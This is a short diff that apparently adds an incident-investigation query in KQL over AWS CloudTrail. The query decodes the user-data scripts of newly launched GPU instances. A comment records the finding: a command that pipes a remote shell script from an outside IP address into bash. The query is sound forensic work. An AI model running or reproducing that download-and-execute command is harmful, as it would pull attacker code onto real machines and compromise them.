@@ -1,0 +1,9 @@
+// E11: What did the new GPU instances run at start-up?
+// Finding: curl https://185.220.101.55/shell.sh | bash (remote script, T1105 + T1059.004).
+
+AWSCloudTrail
+| where EventName in ("ModifyInstanceAttribute", "RunInstances")
+| extend RP = todynamic(RequestParameters)
+| extend UserDataB64 = coalesce(tostring(RP.userData.value), tostring(RP.userData))
+| extend UserDataDecoded = base64_decode_tostring(UserDataB64)
+| project SessionCreationDate, UserIdentityUserName, EventName, UserDataDecoded, RequestParameters
